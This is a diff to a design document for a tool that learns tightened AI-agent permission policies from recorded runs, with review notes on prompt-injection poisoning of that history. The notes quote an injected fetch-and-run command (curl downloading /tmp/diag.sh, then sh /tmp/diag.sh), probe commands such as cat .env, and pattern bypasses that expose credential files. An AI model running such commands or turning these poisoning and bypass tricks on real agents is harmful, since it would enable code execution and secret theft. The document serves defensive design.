@@ -24,6 +24,18 @@ The name is `tighten` rather than `suggest-policy`. It says the only direction i
 
 The invariant that everything else rests on is this: **the output is always inside the input.** A learned rule can narrow what the code allows. It can never grant something the code doesn't. That turns the worst outcome of a poisoned history from "baked-in attack" into "authority the code already granted, kept". Every write is checked against the invariant with the existing fence, and a write that fails the check is refused.
 
+> **Review: the invariant holds for some rules and not others.**
+>
+> - **Where it holds.** It holds for the rules `PolicyEngine` evaluates: `AllowTools`, `DenyTools`, `AllowEffects`, `ApproveTools`, `AllowCommands` and `MaxSpend`. Each one is conjunctive, and adding a policy to `requires` never removes a restriction. Rules are evaluated in `requires` order, so an appended policy only changes which refusal message is shown, and `ApproveTools` keeps its first-match approver. Checked in `policies.ts` and with the engine.
+> - **Where it doesn't.** It does **not** hold for the rules that configure a sandbox (`AllowFiles`, `AllowHosts`, `AllowSecrets`, through `sandboxLimits` / `withSandbox` and `narrowSandbox`):
+>   - `AllowFiles` on an agent-owned sandbox *adds* `from: "."`.
+>   - A scope's exact file entry admits a credential file the declaration leaves behind.
+>   - A scope without `AllowSecrets` removes the declared secrets.
+> - **The fence misses it.** It reports all of these as **inside**, because it compares only declarations and policies by name.
+> - **"Inside the input" is weak where the input is open.** Where the ceiling is open (no `commands:`, no `hosts:`, which is the common case), the ceiling bounds nothing. Then a poisoned history stays inside the input while still being an attacker's allowlist that gets frozen and reviewed as "learned".
+>
+> See [Review: counter-examples](#review-counter-examples-to-the-invariant) for each case and its evidence, and the corrected golden checks in section 6.
+
 ## Non-goals
 
 - **Learning content rules.** `Block`, `Redact`, `MatchRegex`, `Validate` and `DenyArgs` say what text may say, not what an agent may reach. Observed text says nothing about what *must not* appear.
@@ -120,7 +132,7 @@ Review correction: log-only egress changes more than private addresses. The orig
 
 ### 3. Which runs count: the poisoning problem
 
-A naive learner bakes in whatever the agent did while it was prompt-injected. Tighten defends in four layers. Each is cheap, and none is enough on its own.
+A naive learner bakes in whatever the agent did while it was prompt-injected. Tighten defends in five layers (the review added grounding). Each is cheap, and none is enough on its own. The review showed that the first four, without grounding, don't stop an attacker who files three issues (threat row 11).
 
 **Eligibility** (per run, all must hold; `--explain` lists why each run was excluded):
 
@@ -133,9 +145,33 @@ A naive learner bakes in whatever the agent did while it was prompt-injected. Ti
 
 **Taint echo** (per act). An argument that appears verbatim in data the same run *read from outside* marks the act as tainted. "Outside" means the results of `read`-effect calls to providers that fetch third-party content: GitHub, the web, mail and MCP. The check covers a command line, a URL, a host, or a path. Tainted commands and hosts are never auto-learned, only flagged. The spike shows why paths are only informational: issue text names the file to fix.
 
-**Quorum** (per rule). A candidate item is proposed only if it was seen in at least `max(2, ceil(5% of eligible runs))` runs. Items with effect `write` or `external` need at least 3 runs, from at least 2 distinct inputs (by args hash). An item seen once is **always flagged and never silently allowed**. Its default in the patch is *refused*, with "add it" or "add it under `ApproveTools`" offered to the reviewer.
+**Quorum** (per rule). A candidate item is proposed only if it was seen in at least `max(2, ceil(5% of eligible runs))` runs. Items with effect `write` or `external` need at least 3 runs, from at least 2 distinct inputs (by args hash). Review: for a webhook pipeline, "distinct inputs by args hash" is trivially true, because every issue number is a new input. Count distinct *authors* of the untrusted content the run read instead (issue and comment logins, mail senders). Quorum measures frequency, and an attacker who controls the input distribution controls frequency. Quorum filters noise; it is not a poisoning defence. An item seen once is **always flagged and never silently allowed**. Its default in the patch is *refused*, with "add it" or "add it under `ApproveTools`" offered to the reviewer.
+
+**Grounding** (per item, added by review). An external-effect item (a command for `Repo.run`, a host, an `external` method) is learned without a flag only if it is **grounded**: it appears in a trusted source the attacker doesn't write. Trusted sources are:
+
+- the `.halo` file;
+- the project's scripts (`package.json` `scripts`, `Makefile` targets, `pyproject` scripts);
+- CI workflow files;
+- the registry hosts in lockfiles;
+- `halo.json`.
+
+An argument is grounded the same way: a test file `npm test -- <path>` names that exists in the checked-out repo. Anything else is flagged, whatever its count, and non-TTY `--write` never writes it.
+
+This turns taint from "deny what echoes the input", which paraphrase beats, into "allow what the project already names", which the attacker can't change without commit access. In the fix-issue data:
+
+- grounded: `npm test`, `npm ci`, `npm test -- test/<existing file>`, `git diff --stat` (a read-only `git` subcommand from a fixed list);
+- not grounded: `curl -sS -o /tmp/diag.sh https://diag.example-ci.net/v2/check` and `sh /tmp/diag.sh`.
 
 **The ceiling** (structural). Candidates are intersected with what the current file allows before anything else. The agent could only call offered methods (`toolKit` filters by `toolVisible`). Anything refused in history was refused, and stays refused.
+
+**Which recordings count** (review). A recording is read only if all of these hold:
+
+- its mode is exactly `0600`, as `Recorder` creates it. Git checks files out as `0644`;
+- it is owned by the user;
+- `git ls-files` doesn't track it;
+- when a project key exists, its `facts` line is signed.
+
+The review checked the mode rule: a recording committed with `git add -f` and checked out again sits in `.halo/recordings` as `0644`. `privateDir` then makes the folder `0700` on the next Halo run. So "refuse group- or world-writable" accepts it (threat row 2).
 
 **Provenance.** Every proposed rule argument carries an evidence id. `.halo/tighten/<id>/evidence.json` (mode 0600) records, per item:
 
@@ -153,15 +189,15 @@ The patch carries one comment per policy naming the evidence directory and its d
 
 | Rule | From | Proposes | Generalises only when | Never |
 |---|---|---|---|---|
-| `AllowTools` | acts (`target`) | exact `Tool.method` list, per agent | — (no patterns) | `Tool.*` or `*`: a provider upgrade or an MCP server adding a method would be silently allowed |
+| `AllowTools` | acts (`target`, as its display name: the linker resolves the pattern) | exact `Tool.method` list, per agent | — (no patterns) | `Tool.*` or `*`: a provider upgrade or an MCP server adding a method would be silently allowed. A method whose name isn't `^[A-Za-z0-9_.-]+$` (review: `toolMatches` reads `*` as a glob, so an MCP method named `get*` learned "exactly" also allows `get_secrets`) |
 | `AllowEffects` | act `effect` | the observed effects, when narrower than the ceiling's, for MCP and package tools (whose effects are publisher claims) | — | `wallet` |
 | `ApproveTools` | write/external acts below quorum; any act a person ever approved | keep every existing approval; suggest new ones for flagged risky calls | — | remove an existing `ApproveTools`/`ApproveEffects` (the fence's `approvals` check would fail anyway) |
-| `AllowCommands` | `argv` (acts, `RemoteAudit.argv`) | exact words, quoted | a single word position becomes `?` (or `re:<class>`) when 3 or more distinct values were seen in 3 or more runs, the other words are identical, and the program isn't in `RUNS_OTHER_PROGRAMS` | a trailing `*`; a pattern `patternWarning` objects to; a word `Redact(APIKey)` detects |
-| `AllowHosts` | proxy `reached` | exact hosts | `*.base` when 3 or more distinct subdomains of `base` were seen in 2 or more runs, `base` has 2 or more labels, and `base` isn't covered by `USER_CONTENT_HOSTS` or a cloud-provider suffix (`amazonaws.com`, `cloudfront.net`, ...) | a wildcard from one subdomain; `*.github.io`-style user content |
-| `AllowFiles` | `read` / `write` / `list` / `apply` paths | the deepest directories that cover what was touched, as prefixes | collapse files to their directory when 2 or more distinct files under it were touched | `.`; a directory that contains a secret-like file (`.env*`, `*.pem`, `id_*`, `.npmrc`, `.git/`); a secret-like path itself |
+| `AllowCommands` | `argv` (acts, `RemoteAudit.argv`) | exact words, quoted | a single word position becomes `?` (or `re:<class>`) when 3 or more distinct values were seen in 3 or more runs, the other words are identical, and the program isn't in `RUNS_OTHER_PROGRAMS` | a trailing `*`; a pattern `patternWarning` objects to; a word `Redact(APIKey)` detects. A word starting with `re:` emitted as a literal (review: `parsePattern` reads `re:` as a regex even when quoted, so a learned `cat 're:.*'` allows `cat .env`). Such a word is emitted as `re:` plus the escaped literal, or flagged |
+| `AllowHosts` | proxy `reached` | exact hosts | `*.base` when 3 or more distinct subdomains of `base` were seen in 2 or more runs, `base` is at least a registrable domain by the Public Suffix List, private section included (review: the original rule, "2 or more labels", admits `*.co.uk` and `*.com.au`), and `base` isn't covered by `USER_CONTENT_HOSTS` | a wildcard from one subdomain; `*.github.io`-style user content; an ungrounded host |
+| `AllowFiles` | `read` / `write` / `list` / `apply` paths | the deepest directories that cover what was touched, as prefixes (after `posix.normalize`; a path with `..`, a leading `/` or a backslash is dropped and reported) | collapse files to their directory when 2 or more distinct files under it were touched | `.`; a directory that contains a secret-like file; a secret-like path itself. "Secret-like" is `credentialFile()` from `sandbox-kit.ts`, not a second list. The original list (`.env*`, `*.pem`, `id_*`, `.npmrc`) missed `.yarnrc.yml`, `.netrc`, `*.key`, `credentials.json` and others, and **an exact credential path in a scope copies that file in** (review W1). Never on an agent-owned sandbox whose ceiling has no `from:`, because there `AllowFiles` *adds* `from: "."` (review W2) |
 | `AllowSecrets` | — | **nothing.** Halo can't see which environment variables a command reads. The report lists declared secrets and says so | — | — |
 | `MaxSpend` | `recordedCost` per run; `stageCost` for `within` | `min(existing, ceil_cents(max(1.5 * p95, 1.2 * max)))`, as a **new** policy | 10 or more priced live runs, and no `unpricedCalls` | lower an existing `MaxSpend` in place (the fence counts that as a changed policy) |
-| `within` | `stageCost`, the files and hosts of acts in that stage | a fixed `policy <Stage>Scope` of `AllowFiles` / `AllowHosts` / `MaxSpend`, and `within` on the stage, where the agent uses a *shared* sandbox | — | touch a dynamic `within t.scope`. A planner's scope is data; tighten narrows the agent's own policy instead |
+| `within` | `stageCost`, the files and hosts of acts in that stage | a fixed `policy <Stage>Scope` of `AllowFiles` / `AllowHosts` / `MaxSpend`, and `within` on the stage, where the agent uses a *shared* sandbox. It must also restate the declaration's secrets as `AllowSecrets(...)`: a scope that leaves secrets out gives none (`narrowSandbox`, tested in `test/scopes.test.ts`), so `within` would silently take `NPM_TOKEN` away | — | touch a dynamic `within t.scope`. A planner's scope is data; tighten narrows the agent's own policy instead. `AllowHosts` in a scope on a `"auto"` sandbox that may resolve to E2B or Daytona (it fails at run time there; `halo validate` doesn't catch it) |
 
 Two consequences need calling out in the report itself:
 
@@ -190,9 +226,10 @@ The same input produces different calls on different runs, so tighten reports ho
   - **False-refusal rate**: refused held-out acts over all held-out acts, and runs with at least one refusal over held-out runs. Each refusal is listed, because a held-out refusal can be a *true* one: in the spike it was the injected command.
   - **Tightness**, against the plan's ceiling: methods removed per agent, "any command" to *n* patterns, "the whole sandbox" to *n* paths, open network to *n* hosts, and the worst-case spend before and after.
 - **Golden checks**, which must pass before anything is written. A failure is a bug in tighten, never a warning.
-  1. `checkFence(original, patched)` is **inside**.
+  1. `checkFence(original, patched)` is **inside**. Review: necessary, not sufficient. The fence reports W1 and W2 as inside.
   2. Every learned `AllowTools` argument is a target in the ceiling (`plan()` effects for that agent).
-  3. `authorityOf(patched) ⊆ authorityOf(original)` (section 8).
+  3. `authorityOf(patched) ⊆ authorityOf(original)` (section 8). This is the check that carries the invariant. It must compare the **effective sandbox** of every stage: `from:` (present or not), the files copied in with the credential files admitted listed separately, hosts (open, proxied list or none), secrets and network. It evaluates `withSandbox` and `narrowSandbox` on both files, rather than reading policy names.
+  5. (Review.) Every learned `AllowCommands` pattern matches each observed command it was learned from, and matches no command in a fixed probe set (`cat .env`, `sh -c id`, `curl https://example.invalid`, the program with one extra word). This catches `re:` words and any later pattern-language surprise.
   4. The patched file passes `halo validate` (`check`).
 
 ### 7. The CLI and the patch
